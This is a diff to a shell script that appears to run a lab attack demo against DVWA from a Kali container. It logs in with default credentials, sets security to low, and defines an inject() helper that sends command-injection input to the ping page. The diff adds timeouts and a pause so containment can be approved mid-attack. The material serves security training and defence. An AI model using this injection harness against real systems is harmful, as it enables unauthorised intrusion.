@@ -79,14 +79,14 @@ limactl shell "$VM" -- sudo docker exec gd-kali sh -c '
 set -e
 C=/tmp/dvwa.cookies; rm -f $C
 tok(){ grep -oP "user_token. value=.\K[a-f0-9]+"; }
-T=$(curl -s -c $C http://gd-dvwa/login.php | tok)
-curl -s -b $C -c $C -d "username=admin&password=password&Login=Login&user_token=$T" http://gd-dvwa/login.php -o /dev/null
-T=$(curl -s -b $C -c $C http://gd-dvwa/setup.php | tok)
-curl -s -b $C -c $C -d "create_db=Create+%2F+Reset+Database&user_token=$T" http://gd-dvwa/setup.php -o /dev/null
-T=$(curl -s -c $C http://gd-dvwa/login.php | tok)
-curl -s -b $C -c $C -d "username=admin&password=password&Login=Login&user_token=$T" http://gd-dvwa/login.php -o /dev/null
-T=$(curl -s -b $C -c $C http://gd-dvwa/security.php | tok)
-curl -s -b $C -c $C -d "security=low&seclev_submit=Submit&user_token=$T" http://gd-dvwa/security.php -o /dev/null
+T=$(curl -s -m 30 -c $C http://gd-dvwa/login.php | tok)
+curl -s -m 30 -b $C -c $C -d "username=admin&password=password&Login=Login&user_token=$T" http://gd-dvwa/login.php -o /dev/null
+T=$(curl -s -m 30 -b $C -c $C http://gd-dvwa/setup.php | tok)
+curl -s -m 30 -b $C -c $C -d "create_db=Create+%2F+Reset+Database&user_token=$T" http://gd-dvwa/setup.php -o /dev/null
+T=$(curl -s -m 30 -c $C http://gd-dvwa/login.php | tok)
+curl -s -m 30 -b $C -c $C -d "username=admin&password=password&Login=Login&user_token=$T" http://gd-dvwa/login.php -o /dev/null
+T=$(curl -s -m 30 -b $C -c $C http://gd-dvwa/security.php | tok)
+curl -s -m 30 -b $C -c $C -d "security=low&seclev_submit=Submit&user_token=$T" http://gd-dvwa/security.php -o /dev/null
 '
 
 SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
@@ -95,7 +95,8 @@ SSH_OPTS=(-o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null
 inject() {
   # $1 = ip-field payload, run as: ping -c4 <this> (DVWA low security, no CSRF token
   # on this page). Passed as a single argv item straight to curl; no nested shell.
-  limactl shell "$VM" -- sudo docker exec gd-kali curl -s \
+  # -m 90: a contained (paused/isolated) dvwa makes the step fail instead of hanging.
+  limactl shell "$VM" -- sudo docker exec gd-kali curl -s -m 90 \
     -b /tmp/dvwa.cookies -c /tmp/dvwa.cookies \
     --data-urlencode "ip=$1" --data-urlencode "Submit=Submit" \
     http://gd-dvwa/vulnerabilities/exec/
@@ -133,6 +134,19 @@ run_step() {
   fi
   printf '{"name":"%s","start":"%s","end":"%s","marker":"%s"}\n' "$name" "$start" "$end" "$mk" >> "$STEPS"
   echo "[s1] $name: $start -> $end (marker=$mk)"
+  hold_if "$name"
+}
+
+hold_if() {
+  # S1_HOLD_AFTER=<step>: wait after that step (demo: approve containment, then the attack resumes).
+  # The attack console's Continue removes the hold file; gives up after 10 minutes and carries on.
+  [ "${S1_HOLD_AFTER:-}" = "$1" ] || return 0
+  touch "$OUT_DIR/hold"
+  echo "[s1] holding after $1 (Continue in the attack console, or rm $OUT_DIR/hold)"
+  local waited=0
+  while [ -e "$OUT_DIR/hold" ] && [ "$waited" -lt 600 ]; do sleep 1; waited=$((waited + 1)); done
+  rm -f "$OUT_DIR/hold"
+  echo "[s1] resuming after $1"
 }
 
 require_file() {
